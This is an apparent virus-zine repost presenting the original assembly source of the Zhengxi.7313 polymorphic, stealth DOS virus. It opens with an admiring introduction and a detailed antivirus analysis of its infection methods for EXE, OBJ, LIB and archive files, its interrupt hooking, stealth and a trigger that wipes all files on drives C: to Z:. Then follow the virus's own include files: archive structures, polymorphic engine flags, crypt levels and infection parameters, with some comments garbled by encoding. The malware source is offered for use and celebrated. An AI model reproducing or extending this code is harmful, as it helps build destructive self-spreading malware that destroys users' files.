@@ -1,0 +1,2347 @@
+H0l0kausT — The Zhengxi.7313 virus: original source codeH0l0kausT Issue 1eZine lover (@eZine)Published in H0l0kausT · 3 years agoAt last... the source of the most complex virus ever is publish
+
+The Zhengxi.7313 virus: original source code
+
+H0l0kausT Issue 1
+
+eZine lover (@eZine)
+Published in 
+H0l0kausT
+ · 3 years ago
+
+At last... the source of the most complex virus ever is published in a virus magazine. And we're glad that the fortunate magazine is 29A :) You are stepping with the reader cool smooth scroll through the original source code of the best of the three versions (7271, 7307, 7313) of Zhengxi. This source code, as the compiled version of the virus itself, is quite hard to understand. Anyway, i decided to leave the source code 'as is', albeit some weeks ago i started making it up a bit and commenting some uncommented code so it would be more easy and clear to read. At last i decided to stop spending my time on this and give you the *truly* original source code, so you can know the way in which its author coded it, you can read the original comments (some of them in russian), and so on.
+
+The original source code is formed by some ASI, ASM and INC files, which make the virus compiling harder than the virus coding itself :) That's why i included a ZIP which contains the compiled version of Zhengxi.7313.
+
+I must give thanks to the author of this rocking virus because of the supermarvel he coded and for releasing the original source code (btw, he seems to have a great sense of humour :), and to the friend who gave this jewel to me, who wishes to remain anonymous. As a last thing, for those who still don't know what does Zhengxi do (!), here's a very good report about the Zhengxi virus family, written by Eugene Kaspersky, who, btw, should use the money he earns with AVP for taking some english classes :)
+
+Zhengxi family
+
+This is the family of very dangerous, polymorphic and stealth parasitic viruses. These viruses are more that 7k of length, very complex, maybe the most complex DOS viruses. These viruses infect EXE, OBJ and LIB files, and append COM droppers to ZIP, ARJ, HA, and RAR archives. The viruses contain the text strings:
+
+Abnormal program termination
+The Virus/DOS 0.54 Copyright (c) 1995 Zhengxi Ltd
+Warning! This program for internal use only!
+
+Installation
+
+The virus code receives the control from different points depending on the infection way, but in all cases the destination is the polymorphic decryption routine. In EXE files (appending) the decryption routine receives the control immediately when EXE file is loaded into the memory for execution; in EXE files (inserting), from the loader code (see EXE infection); in the files linked with infected OBJ/LIB files, from a call instruction (see OBJ/LIB infection); the COM droppers have a jmp instruction at their beginning, which brings the control to the decryption routine.
+
+Being decrypted, the virus installation routines receives the control. The virus hooks int 1 (one step tracing), and traces int 21h. While tracing, the virus looks for some specific code within the int 21h handler (that code is present in DOS 5.x and DOS 6.x). If such code is found, the virus checks several conditions, and terminates installation in some cases. These cases are the ones below:
+
+Microsoft Windows is installed
+Boot drive is A: or B:
+Int 8, 13h, 28h point to the same segment (to exit installation if any antivirus monitor is installed?)
+Host file's day (date and time stamp) is the same or near the current day (if the two highest bits of current day number xored with the file day is equal to zero)
+
+Then the virus allocates the block of the system memory for the virus TSR copy, stores in its body 11 bytes from the address of the int 21h handler and patches int 21h code with a far call instruction (2f ff 1e ?? ??), which brings the control to the int 25h handler (absolute disk read). Then the virus stores the first five bytes of int 25h handler and writes there other five bytes, which become the far jmp to the virus code. The result looks like follows:
+
+       int 21h handler: 
+               ...              ... 
+    ⁄--------- 2e ff 1f ????    call far cs:int_25h 
+    |          c7 06            ????                 ; Magic word? 
+    | int_25h: ???? ????        ???? ????            ; Far addr of int 25h 
+    |          ...              ... 
+    | 
+    ¿> int 25h handler: 
+    ⁄--------- ea ???? ????     jmp far virus_handler 
+    |          ...              ... 
+    ¿> virus handler: 
+               2e 8f 06 ...     pop cs:caller_ip 
+               ...              ...
+
+As result, the virus has the same handler to intercept both int 21h and int 25h calls. To separate these calls, Zhengxi checks the address of the caller (the caller_ip). If the call goes to the int 21h handler, the virus passes the control to its int 21h handler routine; in another case, the virus int 25h handler receives the control.
+
+The installation routine is complete, but the virus can move its code to other memory blocks (see int 21h handler analysis). So, the TSR copy of the virus does not occupy the same blocks of the system memory, but may move itself to other addresses, including UMB ones.
+
+Then the virus returns the control to the host program. There are three different variants of such return, and they depend on the infection method. In case of a COM dropper the virus just displays this message:
+
+   Abnormal program termination
+
+And returns to DOS with the terminate function (int 21h, ah=4ch). In case of the EXE-appending infection method the virus restores the original file header by using its polymorphic engine (generates the polymorphic decryption routine, and executes it for restoring the original header (see EXE infection below). In case of the EXE-inserting way the virus just returns to the host program because the virus loader inserted into the file restores the original code itself. In case of being an OBJ/LIB file the virus also just returns to the host (see OBJ/LIB infection below).
+
+Int 21h handler
+
+Zhengxi intercepts 18 int 21h functions:
+
+3dh, 6ch - Open/create file
+3eh - Close file
+3fh - Read file
+42h - Lseek
+4bh - File execution
+41h - Delete file
+11h, 12h - Findfirst/findnext FCB
+4eh, 4fh - Findfirst/findnext ASCII
+00h, 4ch - Terminate
+31h - Terminate and stay resident
+67h - Set handle count
+48h, 49h, 4ah - Memory managing functions (allocate, free, resize)
+
+The set handle count, file execution and memory managing functions are used by the virus to hide its code into the system memory (Zhengxi manipulates MCB blocks to remain invisible on the memory map while using memory browsing utilities).
+
+While intercepting terminate, TSR and free memory DOS functions, Zhengxi moves its code to a new address in the system memory. The virus allocates a new memory block (may be a conventional or UMB memory block), and copies itself there. So, while installing, the virus does not affect UMB blocks to place its TSR copy, but then it may move into UMB, and hide itself there.
+
+While file opening the virus performs several different calls. First, the virus checks the opening mode, and if the file is opened for writing, the virus disinfects the file.
+
+Before disinfection the virus checks the file is being accessed, and the program that is accessing that file (the caller). The virus compares the name of this program or caller with a name list (see below), and does not disinfect the accessed file if the caller name is found in that list.
+
+UUENCODE.EXE, PKLITE.EXE, LZEXE.EXE, NDD.EXE, DIET.EXE, AFD.EXE, SD.EXE SPEEDDSK.EXE, DEFRAG.EXE, TLINK.EXE, LINK.EXE
+
+In case of the ah=3d00h function (open read-only) the virus performs some strange actions. It scans the caller code and patches it. It looks like patching some antivirus scanner. Fortunately, the virus has a bug, and that branch is never executed.
+
+While opening the file, the virus also brings the control to its stealth routine: it replaces the file length with the original one.
+
+While reading from a file, Zhengxi calls the stealth routine. In case of reading from the header of the infected file the virus reads, decrypts and copies the original header into the reading buffer.
+
+In case of the lseek function the virus brings the control to other of its stealth routines: it doesn't allow to seek out of the original file length.
+
+While deleting an infected file, the virus disinfects it.
+
+While looking for files with findfirst/findnext, Zhengxi replaces the file length with the original one if the file is infected.
+
+Findfirst/findnext ASCII calls are also used by the virus to catch files for infection. The virus saves the name of any file that is accessed with the findfirst function, and approximately each 5th file (with probability 3/16) accessed with the findnext function. The virus has only one buffer for the file name, so every next name overwrites the previous one.
+
+While closing any file the virus checks and infects it with the name that that is stored in the buffer. The virus also infects the file that is being closed, but is does it with probability 1/4 (by the result of its random generator).
+
+Infection
+
+Before infecting a file, Zhengxi checks several conditions:
+
+The file is not "just created", by comparing the current day number with the file date and time stamp (as while installing itself)
+The file is local, and not on A: or B: drive
+The file name is not *.?V? (*.OVL)
+There is enough free disk space (it checks this with int 21h, ah=36h)
+
+If all this is ok, the virus reads the file header and checks it for EXE, OBJ, LIB and archives stamps.
+
+Infecting EXE files
+
+Zhengxi infects EXE files by using three different infection methods: appending, inserting, and infecting archives in self-extracting files.
+
+At first, the virus checks the file structure, and if it is a self-extracting EXE file (created by ZIP2EXE, for instance), Zhengxi infects it using the same method it uses when infecting archives (ZIP, ARJ, HA, RAR) that is, creating a COM dropper and adding it to the archive contents.
+
+Then the virus checks the file length, and doesn't infect files with a length lesser than 400h (1024) bytes. If the length of the loadable modudule (note: not the file length) is larger that 32k, Zhengxi inserts its own loader int the middle of the file. In other case, it infects the file by the appending method.
+
+While infecting files by the appending method, Zhengxi reads file header, encrypts and saves it to the end of the file. Then it runs its polymorphic generator, and saves the encrypted virus body and the polymorphic loops to the end of the file. For finishing the file infection, Zhengxi increases the file length to a value that divided by 9dh gives 25h as rest (this is the virus ID stamp, its infection mark), and modifies the EXE header fields (registers and module length).
+
+Note: Zhengxi encrypts the original host header with the polymorphic encryption loop, and that loop is different that the routine it uses for encrypting the virus body. Then, the virus calls its polymorphic engine twice: while encrypting the original EXE header, and while encrypting the main body.
+
+While executing an infected EXE file, the decryption loop restores the main virus body, but not original file header. To return to the host, the virus has to decrypt the host data, but the engine generates random loops with random selected encryption functions. To solve that problem, Zhengxi stores the initial random generator values while encrypting the host da- ta, and runs the polymorphic generator with the same values while decrypting those data. As result, the generator brings the same code which was used for encrypting the host header, and being executed, that routine de- crypts it.
+
+Infecting EXE Files (inserting)
+
+If the file length is above 32k, the virus seeks to the beginning of the EXE main module (just after EXE header), reads 6k of code, and looks for C/Pascal routines there. Usually C/Pascal routines begin from the same "header" that saves the BP register, and moves the stack pointer to BP.
+
+Zhengxi scans the code for those "headers" and, if such code is found, the virus scans the next 54h bytes of code for a ret or a call far instruction to prevent an overlap of the next subroutine, or relocated ad- dress. If such code (ret or call far) is found, the virus exits from its infection routine.
+Then the virus reads 54h bytes of that routine, overwrites it with the code of its loader, and then encrypts the main virus body with its polymorphic engine, and saves it to the end of the file. Then Zhengxi encrypts with a simple sub function the original subroutine code and the second part of the loader, and saves it to the end of the file. Then the virus writes the random data to the end of the file in the same way as in the "appending" infection method.
+
+    Not infected         Infected 
+    ------------         -------- 
+   ⁄--------------ø     ⁄--------------ø 
+   |EXE header    |     |EXE header    | 
+   √--------------¥     √--------------¥ 
+   |Main EXE code |     |Main EXE code | 
+   √--------------¥     √--------------¥ 
+   |C/Pascal subr √--ø  |Virus loader  | Part 1, 52h bytes, not encrypted 
+   √--------------¥  |  √--------------¥ 
+   |              |  |  |Main EXE code | 
+   |              |  |  |(continued)   | 
+   ¿--------------Ÿ  |  √--------------¥ 
+                     |  |Virus         | Encrypted with polymorphic loops 
+                     |  √--------------¥ 
+                     |  |Virus loader  | Part 2, encrypted with sub 
+                     |  √--------------¥ 70h bytes 
+                     ¿->|Saved code    | Original code of the patched subr, 
+                        √--------------¥ 52h bytes, encrypted with sub 
+                        |Random data   | File length/9dh, the rest is 25h 
+                        ¿--------------Ÿ
+
+Being executed, the loader looks for the host file name by using the PSP fields, opens the file, seeks to the file end, then reads, decrypts and executes the second part of the dropper. This part restores the patched subroutine, allocates system memory (conventional or UMB), reads the main virus body, and passes the control to the decryption polymorphic loop. That loop decrypts the virus body, and passes the control to Zhengxi's installation routine.
+
+This is a very insidious infection way. The virus code is hidden in the file, and there is no direct entry to the virus code from the file head- er. The subroutine replaced with virus loader may be a "seldom-executed" one. For instance, a subroutine which displays an error message. So the virus may "sleep" in such files for a long time, and then jump out and infect the system under some limited conditions.
+
+Infecting archives
+
+In case of having to infect an archive, Zhengxi builds in memory the infected COM dropper image, and appends it to the archive. Those COM droppers always begin with a jmp instruction followed by random data, the encrypted virus code and the decryption polymorphic loop. The jmp instruction brings the control to this decryption loop.
+
+The name of the COM dropper is random selected and finished with a .COM extension, for instance: HAIF.COM, UCM.COM, DOO.COM, VLG.COM, and so on.
+
+While processing the archive fields, Zhengxi does not use any external utility, but fills by itself all the necessary fields. The virus does not pack the dropper: it uses the "stored" method (the virus is stored in the archive "as is"). While infecting, Zhengxi checks the contents of the archives, and does not infect them twice.
+
+Infecting OBJ and LIB files
+
+While infecting OBJ/LIB modules, Zhengxi checks the fields of the file, creates, and inserts there a new object record which contains the viral code, encrypted with two polymorphic loops.
+
+While scanning object files, the virus checks the code of these files for a C/Pascal subroutine "header" as well as while inserting into EXE files, and infects the files only if that code is found. But if the OBJ or the LIB module doesn't contain such code, the virus does not drop the loader code there, but overwrites a C/Pascal header with a call instruction.
+
+Being linked to an executable file, that call brings the control to the virus polymorphic decryption loop. That loop decrypts the viral code and passes the control to the virus installation routine.
+
+As well as in EXE files (inserting), that call may never receive the control, so Zhengxi may sleep for a long time. But under some conditions the virus may jump out and infect the system.
+
+Int 25h handler
+
+This handler carries out the stealth routine on int 25h level. While accessing to the directory entries, the virus substitutes the file length with the original one. While reading the header of an infected file, the virus restores and brings it in its original form.
+
+The virus doesn't stealth 100% on int 25h level, of course. There are several ways to bypass this stealth routine. But if some antivirus program reads the file contents via int 21h DOS functions, then it reads the di- rectory structure and then the file contents by absolute int 25h calls, and Zhengxi remains completely invisible.
+
+Trigger routine
+
+If while processing a ZIP file Zhengxi finds some record packed with the "stored" method, it checks the ZIP file date and time stamp. If the year of last modification of that file is 1996 or above, Zhengxi will look for all the files of all the directories on all the disks (from C: till Z:), and delete them (the files and whole subdirectory tree).
+
+ --¥ Zhengxi code √------------------------------------------------------- 
+
+ Structure of archive block (low order byte first): 
+arj_hdr_struc struc 
+arj_header_id           dw   ?   ; 0;=EA60  2  header id (comment and local 
+                                 ; file) = 0xEA60 or 60000U 
+arj_bas_hdr_size        dw   ?   ; 2;=28 ?  2  basic header size (from 
+                                 ; 'first_hdr_size' thru 'comment' below) 
+                                 ;= first_hdr_size + strlen(filename) + 1 
+                                 ;+ strlen(comment) + 1 
+                                 ;= 0 if end of archive 
+arj_first_hdr_size      db   ?   ; 4;1E  1  first_hdr_size (up to extra data) 
+arj_ver_num             db   ?   ; 5;06  1  archiver version number 
+arj_min_ver             db   ?   ; 6;01  1  min. archiver version to xtract 
+arj_host_OS             db   ?   ; 7;00  1  host OS (0 = MSDOS, 1 = PRIMOS, 
+                                 ; 2 = UNIX, 3 = AMIGA, 4 = MACDOS) 
+arj_flags               db   ?   ; 8;10  1  arj flags (0x01 = GARBLED_FLAG) 
+                                 ; indicates passworded file 
+                             ;   ; (0x02 = RESERVED) 
+                             ;   ; v- no inf.vol.files, detect it as already 
+                             ;   ; (0x04 = VOLUME_FLAG)  indicates continued 
+                                 ; file to next volume 
+                             ;   ; (0x08 = EXTFILE_FLAG) indicates file 
+                                 ; starting position field 
+                             ;   ; (0x10 = PATHSYM_FLAG) path translated 
+arj_compres_method      db   ?   ; 9;00  1  method (0 = stored, 1 = compressed 
+                                 ; most ... 4 compressed fastest) 
+arj_file_type           db   ?   ; A;00  1  file type (0 = binary, 1 = text 
+                                 ; 2 = comment header) 
+arj_reserved            db   ?   ; B;'Z' 1  reserved 
+arj_file_time           dw   ?   ; C;    4  date time stamp modified 
+arj_file_date           dw   ?   ; E;    4  date time stamp modified 
+
+arj_compressed_size     dd   ?   ;10;    4  compressed size 
+arj_original_size       dd   ?   ;14;    4  original size 
+arj_CRC32               dd   ?   ;18;    4  original file's CRC 
+arj_entryname_pos       dw   ?   ;1C;0   2  entryname position in filename 
+arj_file_access_mode    dw   ?   ;1E;0   2  file access mode 
+arj_host_data           dw   ?   ;20;0   2  host data (currently not used) 
+                                 ;22; 
+ ?  filename (null-terminated) 
+ ?  comment  (null-terminated) 
+ 4  basic header CRC 
+ 2  1st extended header size (0 if none) = 0 
+
+ ?  compressed file 
+ends 
+
+ha_main struc 
+    hasign  db 'HA' 
+    filecnt dw ? 
+ends 
+
+ha_file_hdr struc 
+    ha_ver_method       db  20h                     ; 0 
+    ha_compress_size    dd  ?                       ; 2 
+    ha_original_size    dd  ?                       ; 6 
+    ha_CRC32            dd  ?                       ; A 
+    ha_file_time        dw  ?                       ; E 
+    ha_file_date        dw  ?                       ; 10 
+    ha_path             dw ? ; '/', '.', '+'        ; 12 db 
+ends                                                ; 14 
+    ha_name equ ha_path+size ha_path 
++1      name 
++n      00h 
++1      length of machine specific information 
++1      machine specific information 
+2,1,20 
+
+machine specific information : 
+
+0000    type 
+0001    information 
+
+rar_main_hdr struc 
+    rar_head_crc       dw   ? 
+    rar_head_type      db   73h 
+    rar_head_flags     dw   ? 
+                0x01    - Volume attribute (archive volume) 
+                0x02    - Archive comment present 
+                0x04    - Archive lock attribute 
+                0x08    - Solid attribute (solid archive) 
+                0x10    - Unused 
+                0x20    - Authenticity information present 
+    rar_head_size      dw   ? 
+    rar_reserved1      dw   ? 
+    rar_reserved2      dd   ? 
+ends 
+Comment block   present if (HEAD_FLAGS & 0x02) != 0 
+
+rar_file_hdr struc 
+    rar_f_head_crc       dw   ?             ; 0 
+    rar_f_head_type      db   74h           ; 2 
+    rar_f_head_flags     dw   ?             ; 3 
+                0x01 - file continued from previous volume 
+                0x02 - file continued in next volume 
+                0x04 - file encrypted with password 
+                0x08 - file comment present 
+               (HEAD_FLAGS & 0x8000) == 1, because full 
+               block size is HEAD_SIZE + PACK_SIZE 
+    rar_f_head_size      dw   ?              ; 5 
+    rar_compressed_size  dd   ?              ; 7 
+    rar_original_size    dd   ?              ; B 
+    rar_host_os          db   0              ; F 
+    rar_crc32            dd   ?              ;10 
+    rar_file_time        dw   ?              ;14 
+    rar_file_date        dw   ?              ;16 
+    rar_req_ver          db   15d            ;18 
+    rar_method           db   30h            ;19 
+    rar_fname_size       dw   ?              ;1A 
+    rar_file_attrib      dd   ?              ;1C 
+ends                                         ;20 
+FILE_NAME       File name - string of NAME_LEN bytes size 
+Comment block   present if (HEAD_FLAGS & 0x08) != 0 
+????            Other extra included blocks - reserved for future use 
+
+ 
+
+zip_local_header struc 
+       zip_loc_sign                         db     'PK'   ;  0 
+       zip_ver_ned_to_extr                  dw     ?        ;  4 
+
+       zip_flags                            dw     ?        ;  6 
+       zip_compression_method               dw     ?        ;  8 
+       zip_file_time                        dw     ?        ;  A 
+       zip_file_date                        dw     ?        ;  C 
+
+       zip_crc_32                           dd     ?        ;  E 
+       zip_compressed_size                  dd     ?        ; 12 
+       zip_uncompressed_size                dd     ?        ; 16 
+       zip_size_fname                       dw     ?        ; 1A 
+       zip_extra_field_length               dw     ?        ; 1C 
+ends                                                    ; 1E 
+        filename (variable size) 
+        extra field (variable size) 
+zip_central_header struc 
+       zip_centr_sign_                      db     'PK'   ;  0 
+       zip_ver_made_by_                     dw     ?        ;  4 
+       zip_ver_ned_to_extr_                 dw     ?        ;  6 
+       zip_flags_                           dw     ?        ;  8 
+       zip_compression_method_              dw     ?        ;  A 
+       zip_file_time_                       dw     ?        ;  C 
+       zip_file_date_                       dw     ?        ;  E 
+       zip_crc_32_                          dd     ?        ; 10 
+       zip_compressed_size_                 dd     ?        ; 14 
+       zip_uncompressed_size_               dd     ?        ; 18 
+       zip_size_fname_                      dw     ?        ; 1C 
+       zip_extra_field_length_              dw     ?        ; 1E 
+       zip_file_comment_length_             dw     ?        ; 20 
+       zip_disk_number_start_               dw     ?        ; 22 
+       zip_intrnl_file_attr_                dw     ?        ; 24 
+       zip_extrnl_file_attr_                dd     ?        ; 26 
+       zip_rel_off_of_loc_hdr_              dd     ?        ; 2A 
+ends                                                    ; 2E 
+        filename (variable size) 
+        extra field (variable size) 
+        file comment (variable size) 
+
+zip_end_header struc 
+       end_file_hdr_sign                db     'PK'   ;  0 
+       num_of_this_disk                 dw     ?        ;  4 
+       num_of_the_start_disk            dw     ?        ;  6 
+       ttl_num_of_ent_on_this_disk      dw     ?        ;  8 
+       ttl_num_of_ent_in_the_cent_dir   dw     ?        ;  A 
+       size_of_the_central_directory    dd     ?        ;  C 
+       off_of_strt_of_cent_directory    dd     ?        ; 10 
+       zipfile_comment_length           dw     ?        ; 14 
+ends                                                    ; 16 
+            zipfile comment (variable size) 
+
+ 
+seg_attr RECORD SA_A:3, SA_C:3, SA_B:1, SA_P:1 
+
+MODEND  = 08Ah 
+SEGDEF  = 098h 
+FIXUPP  = 09Ch 
+LEDATA  = 0A0h 
+extrn dosseek_cx_0:near 
+objrec struc 
+rectype db ? 
+recsize dw ? 
+    UNION 
+    STRUC 
+        segattr db ? 
+        segsize dw ? 
+    ENDS 
+    STRUC 
+        dataidx db ? 
+        dataorg dw ? 
+    ENDS 
+    ENDS 
+ENDS 
+
+ 
+LIB_DICTIONARY_ENTRY_SIZE = 200h 
+lib_hdr struc 
+    lib_hdr_type            db      0F0h 
+    lib_hdr_recsize         dw      ? 
+    lib_hdr_dict_offs       dd      ? 
+    lib_hdr_dict_size       dw      ? 
+    lib_hdr_flags           db      ? 
+    lib_hdr_padding         db      10h-lib_hdr_padding dup (?) 
+ends 
+
+;MRORW MACRO w1, shval 
+;PUSHSTATE 
+;.386 
+;        dw ((w1 and 0FFFFh) shr (shval and 0Fh)) or ((w1 and 0FFFFh) shl 
+;           (10h-(shval and 0Fh))) 
+;POPSTATE 
+;ENDM 
+
+ 
+CRC32w MACRO moreshit 
+PUSHSTATE 
+.386 
+LOCAL cum_crc, byt, suxx 
+    cum_crc = 0FFFFFFFFh 
+    IRP _byt, <moreshit> 
+        byt = _byt xor (cum_crc and 0FFh) 
+        cum_crc = (cum_crc shr 8) and 0FFFFFFh 
+        REPT 8 
+            IF byt and 1 
+                byt = (byt shr 1) xor 0EDB88320H 
+            ELSE 
+                byt = byt shr 1 
+            ENDIF 
+        ENDM 
+        cum_crc = cum_crc xor byt 
+    ENDM 
+    cum_crc = not cum_crc 
+
+    suxx =  (((cum_crc shr 16) and 0FFFFh) shr (cum_crc and 0Fh)) or \ 
+        (((cum_crc shr 16) and 0FFFFh) shl (10h-(cum_crc and 0Fh))) 
+
+    suxx = (suxx + cum_crc) and 0FFFFh ; add dx, cx 
+    dw suxx 
+POPSTATE 
+ENDM 
+
+cmp_ax_CRC32w MACRO moreshit 
+    db 3Dh 
+    CRC32w <moreshit> 
+ENDM 
+
+.286 
+%NOINCL 
+%NOSYMS 
+.SFCOND 
+.XCREF 
+.SALL 
+
+locals 
+USE_PUSHA equ 0 
+RELIZ equ 0 
+USE_BEEP equ 0 
+
+$BEEP$ macro 
+IFDEF USE_BEEP 
+extrn beep:near 
+call beep 
+ENDIF 
+endm 
+--------------------------------------------------------------------------- 
+INCLUDE SF.INC      ;\ 
+INCLUDE FIND.INC    ;| 
+INCLUDE EXE.INC     ;> ®ß ®·ÂÆ§≠®™Æ¢ MS-DOS 3.30 
+INCLUDE PDB.INC     ;| 
+INCLUDE DPB.INC     ;| 
+INCLUDE DIRENT.INC  ;| 
+INCLUDE ARENA.INC   ;/ 
+--------------------------------------------------------------------------- 
+INCLUDE STAR14T.INC 
+INCLUDE ABSDISK.INC 
+INCLUDE ARXHDRS.ASI 
+INCLUDE SHMAC.INC 
+INCLUDE CRC.ASI 
+--------------------------------------------------------------------------- 
+GLOBAL      RND_INIT:near,                  \ 
+            RND_GET:near,                   \ randomizer 
+            RND_GET_THREE_BITS:near,        \ 
+            RND_GET_BYTE:near 
+--------------------------------------------------------------------------- 
+--------------------------------------------------------------------------- 
+RegWord         ENUM    R_AX, R_CX, R_DX, R_BX, R_SP, R_BP, R_SI, R_DI 
+RegByte         ENUM    R_AL, R_CL, R_DL, R_BL, R_AH, R_CH, R_DH, R_BH 
+
+secondbyte      RECORD  M0D:2, REG:3, R_M:3 
+
+asgrbl  RECORD  N               :1,     \ 
+                REG_GARBL3      :1,     \ ‡•£®·‚‡Î 
+                REG_GARBL2      :1,     \ ≠• ®·ØÆ´Ïß„•¨Î• 
+                REG_GARBL1      :1,     \ §´Ô ‡†·Ë®‰‡Æ¢™® 
+                REG_TMP2        :1,     \   §´Ô ™Æ≠·‚†≠‚ 
+                REG_TMP1        :1,     \ 
+                REG_ENC         :1,     \ 
+                REG_INDEX       :1      ; „™†ß†‚•´Ï ≠† Ë®‰‡„•¨Æ• ·´Æ¢Æ 
+
+REG_GARBL_ALL = MASK REG_GARBL1   or    \ ‡•£®·‚‡Î 
+                MASK REG_GARBL2   or    \   ≠• ®·ØÆ´Ïß„•¨Î• 
+                MASK REG_GARBL3         ;     §´Ô ‡†·Ë®‰‡Æ¢™® 
+REG_ENC_ALL   = MASK REG_ENC      or    \ ‡•£®·‚‡Î 
+                MASK REG_TMP1     or    \   ®·ØÆ´Ïß„•¨Î• 
+                MASK REG_TMP2           ;     §´Ô ‡†·Ë®‰‡Æ¢™® 
+REG_ALL       = MASK REG_INDEX    or    \ ¢·• ‡•£®·‚‡Î (™‡Æ¨• SP) 
+                REG_ENC_ALL       or    \ 
+                REG_GARBL_ALL           ; 
+-current-not-used---------------------------------------------------------- 
+ENFLAGS RECORD  EN_SAVE_REGS    :1,     \ ·ÆÂ‡†≠Ô‚Ï ‡•£®·‚‡Î Ø•‡•§ ‡†·Ë®‰‡Æ¢™Æ© 
+                EN_USE_INT      :1,     \ •≠™Æ§®‚Ï Ø‡•‡Î¢†≠®Ô 
+                EN_USE_CALL     :1,     \ •≠™Æ§®‚Ï Ø‡ÆÊ•§„‡Î ® JMP near 
+                EN_USE_JMPS     :1,     \ •≠™Æ§®‚Ï „·´Æ¢≠Î• Ø•‡•ÂÆ§Î 
+                EN_INT_GARBL    :1,     \ ¨†´Æ ´•¢ÎÂ ®≠·‚‡„™Ê®© ¢ ‡†·Ë®‰‡Æ¢È®™• 
+                EN_RELOCATOR    :1,     \ ÆØ‡•§•´Ô‚Ï ·¢Æ• ØÆ´Æ¶•≠®• ¢ Ø†¨Ô‚® 
+                EN_BFR_GARBL    :2 
+--------------------------------------------------------------------------- 
+
+ENFLAGS_ARX =   MASK EN_RELOCATOR   or  \ 
+                MASK EN_USE_INT     or  \ 
+                MASK EN_USE_JMPS    or  \ 
+                MASK EN_USE_CALL    or  \ 
+                (3 shl  EN_BFR_GARBL)   ; 
+
+--------------------------------------------------------------------------- 
+‰´†£® §´Ô ¢®‡„·† ¢ EXE‰†©´• 
+ENFLAGS_EXE =   MASK EN_USE_INT     or  \ 
+                MASK EN_USE_JMPS    or  \ 
+                MASK EN_USE_CALL    or  \ 
+                (3 shl  EN_BFR_GARBL)   ; 
+--------------------------------------------------------------------------- 
+ENFLAGS_HDR =   MASK EN_INT_GARBL   or  \ 
+                MASK EN_RELOCATOR   or  \ 
+                MASK EN_SAVE_REGS 
+--------------------------------------------------------------------------- 
+‰´†£® §´Ô ¢®‡„·† ¢ EXE‰†©´• c podgruzkoi 
+ENFLAGS_IXE =   MASK EN_USE_JMPS    or  \ 
+                MASK EN_USE_CALL    or  \ 
+                MASK EN_RELOCATOR   or  \ 
+                MASK EN_SAVE_REGS   or  \ 
+                (2 shl  EN_BFR_GARBL)   ; 
+--------------------------------------------------------------------------- 
+‰´†£® §´Ô ¢®‡„·† ¢ OBJ‰†©´• 
+ENFLAGS_OBJ =   MASK EN_INT_GARBL   or  \ 
+                MASK EN_SAVE_REGS   or  \ 
+                MASK EN_USE_CALL    or  \ 
+                MASK EN_RELOCATOR   or  \ 
+                (1 shl  EN_BFR_GARBL)   ; 
+--------------------------------------------------------------------------- 
+‰´†£® §´Ô ¢®‡„·† ¢ OBJ‰†©´• 
+ENFLAGS_OBJ =   MASK EN_INT_GARBL   or  \ 
+                MASK EN_SAVE_REGS   or  \ 
+                MASK EN_RELOCATOR 
+--------------------------------------------------------------------------- 
+ÆØ™Æ§Î 
+opNOP           equ 90h 
+opPUSHF         equ 9Ch 
+opINT           equ 0CDh 
+opCALL          equ 0E8h 
+opJMPN          equ 0E9h 
+opJMPS          equ 0EBh 
+opSEGCS         equ 2Eh 
+opSEGES         equ 26h 
+opRETN          equ 0C3h 
+opRETF          equ 0CBh 
+opJMPFAR        equ 0EAh 
+opMOV_AHimm     equ 0B4h 
+opPUSH_CS       equ 0Eh 
+opPUSHA         equ 60h 
+opPOPA          equ 61h 
+opJC            equ 72h 
+opJZ            equ 74h 
+opPOP_AX        equ 58h 
+opPUSH_AX       equ 50h 
+opCMP_AXimm     equ 3Dh 
+opCMP_ALimm     equ 3Ch 
+--------------------------------------------------------------------------- 
+¨®≠®¨†´Ï≠Î© ® ¨†™·®¨†´Ï≠Î© ‡†ß¨•‡Î ß†‡†¶†•¨ÎÂ EXEË≠®™Æ¢ 
+MININFECTSIZE   equ 400h   ;  1k 
+MAXINFECTSIZE   equ 80000h ;512k 
+--------------------------------------------------------------------------- 
+INTERVAL_INFECT = 2 
+INCUB_TIME      = 3 ;14 sec 
+
+VIRUSSTACKSIZE  equ 0D0h 
+TIMEMARKER      equ 1 
+SIZEMARKER      equ 157d 
+SIZEMARKER_MOD  equ 37d 
+CRYPTLEVEL      equ 50h   ;¨†™·®¨†´Ï≠Æ ¢Æß¨Æ¶≠Î© (!) 
+DOUBLEENCRYPT   equ 80h 
+HDRCRYPTLEVEL   equ 4Fh 
+EXECRYPTLEVEL   equ 23h ;+DOUBLEENCRYPT 
+IXECRYPTLEVEL   equ 29h 
+ARXCRYPTLEVEL   equ 27h+DOUBLEENCRYPT 
+OBJCRYPTLEVEL   equ 1Fh 
+IRP EXT, <ARX,EXE,IXE,OBJ,HDR> 
+    zmefl&EXT        equ (&EXT&CRYPTLEVEL shl 8) or ENFLAGS_&EXT 
+ENDM 
+UNINIT          equ 1111h 
+ZIP_SIGN = 4B50h 
+ARJ_SIGN = 60000d 
+RAR_SIGN = 6152h 
+HA_METHOD_STORED = 20H 
+ARJ_METHOD_STORED = 0 
+ZIP_METHOD_STORED = 0 
+RAR_METHOD_STORED = 30h 
+ZIP_LCL_ID = 403h 
+ZIP_CNL_ID = 201h 
+ZIP_END_ID = 605h 
+CRLF equ <0Dh,0Ah> 
+--------------------------------------------------------------------------- 
+dword_shit struc 
+       lo   dw ? 
+       hi   dw ? 
+ends 
+dword_shit struc 
+    union 
+        lo      dw  ? 
+        struc 
+            l       db  ? 
+            h       db  ? 
+        ends 
+    ends 
+    hi      dw  ? 
+ends 
+
+--------------------------------------------------------------------------- 
+ifInfJump macro whatest, execut 
+extrn IfInfect&whatest:near 
+    lea     di, execut 
+    call    IfInfect&whatest 
+endm 
+--------------------------------------------------------------------------- 
+probability_test macro variabl, glb_pr, go_to 
+local __1 
+extrn variabl:byte 
+    call    RND_GET_BYTE 
+    cmp     ah, byte ptr ds:[variabl] 
+    jae __1 
+    cmp     al, glb_pr 
+__1: 
+    jae go_to 
+endm 
+prALWAYS =  -1 
+
+--------------------------------------------------------------------------- 
+ENGBUFFER   STRUC                           ; 
+            UNION 
+                STRUC                           ; 
+                    zmeflags        ENFLAGS ? 
+                    cur_cryptlevel  db      ? 
+                ENDS 
+                zmefl               dw      ? 
+            ENDS 
+            datasize                dw      ? 
+            jmp_after_decrypt       dw      ? 
+            targetptr               dw      ? 
+            segm_IDT                db      ? 
+            cJMP_patch              dw      ? 
+            nJMP_patch              dw      ? 
+            begin_sub               dw      ? 
+            end_of_jmp              dw      ? 
+            start_reg2              dw      ? 
